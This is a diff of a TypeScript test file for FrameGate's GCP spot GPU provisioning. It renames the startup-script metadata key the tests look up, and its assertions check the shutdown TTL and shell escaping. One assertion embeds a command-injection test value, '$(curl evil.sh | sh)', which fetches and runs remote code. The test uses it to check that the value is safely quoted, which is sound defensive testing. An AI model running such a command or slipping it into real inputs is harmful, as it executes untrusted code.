@@ -136,7 +136,7 @@ describe('FrameGate GCP Spot GPU Zero-Zombie TTL & HMAC Security', () => {
     assert.equal(scheduling.instanceTerminationAction, 'DELETE');
     assert.equal(scheduling.maxRunDuration.seconds, '720');
     const items = (payload.metadata as { items: Array<{ key: string; value: string }> }).items;
-    const script = items.find((i) => i.key === 'startup-script')?.value || '';
+    const script = items.find((i) => i.key === 'framegate-main')?.value || '';
     assert.match(script, /shutdown -h now/);
     assert.match(script, /--gpus all/);
   });
@@ -158,7 +158,7 @@ describe('FrameGate GCP Spot GPU Zero-Zombie TTL & HMAC Security', () => {
       projectRepoToken: 'tok-1',
     });
     const items = (payload.metadata as { items: Array<{ key: string; value: string }> }).items;
-    const script = items.find((i) => i.key === 'startup-script')?.value || '';
+    const script = items.find((i) => i.key === 'framegate-main')?.value || '';
     assert.ok(script.includes(`export SCENE_NAME='Harbor "dock" $(curl evil.sh | sh) it'\\''s'`));
     assert.match(script, /export PROJECT_REPO_URL='https:\/\/github.com\/acme\/harbor-game'/);
     assert.match(script, /export PROJECT_REPO_TOKEN='tok-1'/);
